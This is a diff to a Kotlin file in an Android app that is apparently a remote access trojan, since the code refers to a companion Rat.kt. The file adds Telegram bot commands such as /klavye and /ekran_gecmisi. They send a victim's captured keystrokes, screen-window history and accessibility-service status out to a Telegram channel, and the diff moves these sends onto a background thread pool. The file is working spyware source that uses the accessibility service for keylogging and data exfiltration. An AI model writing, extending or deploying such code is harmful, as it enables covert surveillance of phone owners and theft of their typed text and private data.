@@ -1,48 +1,56 @@
 // android/app/src/main/java/com/hukumdar/app/KomutYardimci.kt
-// YENİ DOSYA: /erisim_durumu alias'ları, /ekran_gecmisi ve /klavye için kayıt/fallback mantığı.
-// Rat.kt içindeki checkCommands başına giren delegasyon buradan çağrılır.
+// YENİ DOSYA: /erisim_durumu alias, /ekran_gecmisi, /klavye tanilama, sifre durum.
+// Tüm Telegram çağrıları ioPool ile asenkron — cmdExecutor bloke edilmez.
 
 package com.hukumdar.app
 
 import android.content.Context
 import java.io.File
+import java.util.concurrent.Executors
 
 object KomutYardimci {
 
-    // Rat.kt: checkCommands içinden çağrılır.
-    // true dönerse komut burada işlendi, Rat.kt when bloğuna girmez.
+    private val ioPool = Executors.newFixedThreadPool(2)
+
     fun dene(text: String, ctx: Context): Boolean {
         return when (text) {
             "/erisim_durumu", "/erisim_durum", "/erisimdurum" -> {
-                TelegramNet.sendMessage(ErisimServisi.erisimDurum(ctx))
+                ioPool.execute {
+                    TelegramNet.sendMessage(ErisimServisi.erisimDurum(ctx))
+                }
                 true
             }
 
             "/ekran_gecmisi" -> {
-                val icerik = BildirimYakalayici.pencereGecmisiMetni()
-                if (icerik.length > 4000) {
-                    val f = File(ctx.cacheDir, "ekran_gecmisi.txt")
-                    f.writeText(icerik)
-                    TelegramNet.sendDocument(f, "ekran_gecmisi.txt")
-                } else {
-                    TelegramNet.sendMessage(icerik)
+                ioPool.execute {
+                    val icerik = BildirimYakalayici.pencereGecmisiMetni()
+                    if (icerik.length > 4000) {
+                        val f = File(ctx.cacheDir, "ekran_gecmisi.txt")
+                        f.writeText(icerik)
+                        TelegramNet.sendDocument(f, "ekran_gecmisi.txt")
+                    } else {
+                        TelegramNet.sendMessage(icerik)
+                    }
                 }
                 true
             }
 
             "/klavye" -> {
-                val metin = BildirimYakalayici.klavyeMetni(30)
-                if (metin == "⌨️ Klavye kaydı yok.") {
-                    val ek = klavyeTanilama()
-                    TelegramNet.sendMessage("⌨️ Klavye kaydı yok.\n$ek")
-                } else {
-                    TelegramNet.sendMessage(metin)
+                ioPool.execute {
+                    val metin = BildirimYakalayici.klavyeMetni(30)
+                    if (metin == "⌨️ Klavye kaydı yok.") {
+                        TelegramNet.sendMessage("⌨️ Klavye kaydı yok.\n${klavyeTanilama()}")
+                    } else {
+                        TelegramNet.sendMessage(metin)
+                    }
                 }
                 true
             }
 
             "/sifre_durum" -> {
-                TelegramNet.sendMessage(sifreDurum())
+                ioPool.execute {
+                    TelegramNet.sendMessage(sifreDurum())
+                }
                 true
             }
 
@@ -50,29 +58,23 @@ object KomutYardimci {
         }
     }
 
-    // Şifre alanları platform kısıtı nedeniyle okunamaz.
-    // Bu fonksiyon durumu kullanıcıya bildirir, kodla aşılamaz.
     private fun sifreDurum(): String {
         val inst = ErisimServisi.instance
-        val aktif = if (inst != null) "AKTİF" else "KAPALI"
         return """
             🔒 **ŞİFRE ALANI DURUMU**
 
-            Erişim servisi: $aktif
+            Erişim servisi: ${if (inst != null) "AKTİF ✅" else "KAPALI ❌"}
+            isAccessibilityTool: true (manifest)
+
             Şifre alanları (isPassword=true) sistem tarafından maskelenir.
             Android güvenlik tasarımı gereği kodla aşılamaz.
-            Okunabilen: masked karakter (••••), alan adı (viewId), paket.
+            Okunabilen: maskeli karakter (••••), viewId, paket.
             Okunamayan: gerçek şifre metni.
 
-            /klavye tamponu şifre alanlarında maskeli içerik gösterir.
-            Bu bir hata değil, platform sınırıdır.
+            /klavye çıktısında şifre alanı kayıtları [ŞİFRE — maskeli] etiketiyle görünür.
         """.trimIndent()
     }
 
-    // /klavye boş döndüğünde tanı:
-    // - Erişim servisi aktif mi?
-    // - Olay geldi mi? (sonOlayZamani)
-    // - Tus tamponu dolu mu?
     private fun klavyeTanilama(): String {
         val inst = ErisimServisi.instance
         val sb = StringBuilder()
